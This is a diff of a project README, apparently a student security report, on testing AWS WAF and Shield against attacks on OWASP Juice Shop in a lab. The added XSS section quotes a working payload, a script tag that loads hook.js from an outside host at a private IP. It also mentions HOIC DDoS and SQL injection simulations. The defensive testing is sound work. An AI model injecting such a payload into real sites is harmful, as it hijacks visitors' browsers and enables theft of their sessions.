@@ -81,18 +81,25 @@ In Milestone 4, the focus is on implementing a comprehensive security architectu
 <img width="630" alt="l" src="https://github.com/user-attachments/assets/fc452c35-79df-4717-ac50-fe46fce82463">
 <img width="993" alt="qwe" src="https://github.com/user-attachments/assets/3c11582d-6052-467f-8b8a-619423311896">
 
-
 ---
 
 #### 6. **Testing and Validation**
    - **Objective:** To validate that the implemented security measures effectively protect the application and meet the security requirements.
    - **Steps:**
      1. **Simulating Attacks:**
-        - *DDoS Simulation*: A DDoS attack simulation was conducted using tools like High Orbit Ion Cannon (HOIC) to test the effectiveness of AWS Shield and WAF in mitigating large-scale attacks (see `tyu.png`).
-        - *SQL Injection Testing*: SQL injection attempts were simulated to ensure that the WAF rules correctly block malicious queries and protect the database from unauthorized access (see `c18.png`).
+        - **DDoS Simulation:** A DDoS attack simulation was conducted using tools like High Orbit Ion Cannon (HOIC) to test the effectiveness of AWS Shield and WAF in mitigating large-scale attacks (see `tyu.png`).
+        - **SQL Injection Testing:** SQL injection attempts were simulated to ensure that the WAF rules correctly block malicious queries and protect the database from unauthorized access (see `c18.png`).
+        - **XSS Attack Simulation:**
+            - **Attack Setup:** Multiple XSS attacks were simulated by injecting a script tag into the OWASP Juice Shop’s review section. The script `<script src="http://10.0.2.15:3000/hook.js"></script>` was used to load a JavaScript file from an external server (see `a.png`, `b.png`, `c.png`, `d.png`, and `g.png`).
+            - **Results:** In some instances, the XSS payload was processed and executed, which triggered an alert box (see `e.png`). This highlighted a vulnerability in the application’s ability to sanitize user inputs.
+            - **Mitigation:** To address this, a custom AWS WAF rule was created to block query strings containing suspicious elements like "iframe" and script tags (see `h.png`). This was confirmed by examining the URL bar showing the malicious payload, demonstrating the type of requests the WAF is configured to handle (see `i.png`).
+
+<img width="431" alt="d" src="https://github.com/user-attachments/assets/01040df3-b9a9-46ac-8458-5dba326dd4ba">
+<img width="1117" alt="g" src="https://github.com/user-attachments/assets/ef8da5af-c478-45ad-b700-c9852bfa9d4a">
+
 
      2. **Monitoring and Analysis:**
-        - *CloudWatch Monitoring*: Monitored the application’s performance and security through CloudWatch, ensuring that the security configurations are working as expected. Metrics such as request counts, error rates, and blocked threats were analyzed to confirm the robustness of the setup (see `dfsdfsdf.png`).
+        - **CloudWatch Monitoring:** Monitored the application’s performance and security through CloudWatch, ensuring that the security configurations are working as expected. Metrics such as request counts, error rates, and blocked threats were analyzed to confirm the robustness of the setup (see `dfsdfsdf.png`).
 
 <img width="417" alt="dfsdfsdf" src="https://github.com/user-attachments/assets/0a6dc824-cd8c-4131-a92d-fd57fea931c5">
 <img width="414" alt="c18" src="https://github.com/user-attachments/assets/0e182db4-a3ae-4114-8a8c-4987f92855d0">
